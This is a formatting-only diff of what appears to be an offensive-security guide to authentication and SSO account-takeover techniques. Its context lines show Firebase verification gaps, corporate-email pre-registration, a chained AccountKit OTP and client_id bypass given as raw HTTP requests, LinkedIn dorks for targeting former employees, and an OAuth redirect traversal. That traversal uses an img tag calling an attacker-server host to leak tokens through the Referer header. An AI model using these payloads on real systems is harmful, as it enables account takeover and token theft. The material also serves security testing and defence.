@@ -78,7 +78,7 @@ Firebase issues JWT immediately on signup — before email verification. If back
 **Indicators:**
 
 | Indicator | Where to Find |
-| -----------|---------------|
+| ----------- | --------------- |
 | `firebaseConfig` or `apiKey` | Page source, JS bundles |
 | Requests to `identitytoolkit.googleapis.com` | Network traffic |
 | `firebaseapp.com` in cookies/storage | Browser dev tools |
@@ -121,6 +121,7 @@ if (!decoded.email_verified) {
 Org exposes internal SSO for employees and external self-registration IDP. External IDP doesn't enforce email verification and doesn't blocklist corporate domains. Attacker pre-registers with victim's corporate email before victim enrolls → when victim's SSO triggers account linking, attacker's pre-registered account merges.
 
 **Attack flow:**
+
 ```
 1. Identify external-facing IDP registration endpoints
 2. Attempt registration using target corporate email (@company.com)
@@ -151,6 +152,7 @@ Content-Type: application/json
 Two chained flaws: OTP confirmation doesn't verify code was sent to presented phone number; relying party doesn't validate `client_id` (audience) of tokens.
 
 **Bug 1 — OTP verification bypass:**
+
 ```http
 POST /update/async/phone/confirm/?dpr=2 HTTP/1.1
 Host: www.accountkit.com
@@ -161,6 +163,7 @@ new_phone_number=[VICTIM_PHONE]&update_request_code=[ATTACKER_CODE]&confirmation
 Response sets `aks` cookie with victim's AccountKit token — despite attacker's OTP code being used for different phone.
 
 **Bug 2 — Missing client_id validation:**
+
 ```http
 POST /v2/auth/login/accountkit?locale=en HTTP/1.1
 Host: api.oauth-rp.example.com
@@ -175,6 +178,7 @@ Host: api.oauth-rp.example.com
 Org runs internal SSO + external self-registration IDP. Internal apps grant access based on email claim without validating `iss`. Former employee's internal account purged but app permissions persist. Attacker registers on external IDP with former employee's email.
 
 **LinkedIn dorks for former employees:**
+
 ```
 site:linkedin.com inurl:/in "field systems" "target company" -intitle:target -inurl:posts
 site:linkedin.com inurl:/in "former" "target company" "engineer"
@@ -199,16 +203,19 @@ Content-Type: application/json
 Redirect parameter validated by prefix only → `../` traversal redirects tokens to page with no/weaker CSP → attacker-posted `<img>` on that page → browser loads image → Referer header contains full URL with tokens.
 
 **Step 1 — Path traversal:**
+
 ```
 .done=https://www.target.example.com/signin/oauth/../../help/forum/en-us/72157668446997150/page14/
 ```
 
 **Step 2 — Embed external image bypassing proxy:**
+
 ```html
 <img src="\/\/www.attacker-server.example.com/pixel.jpg" />
 ```
 
 **Replay tokens:**
+
 ```
 https://www.target.example.com/signin/oauth/?token={stolen-token}&session={stolen-session}
 ```
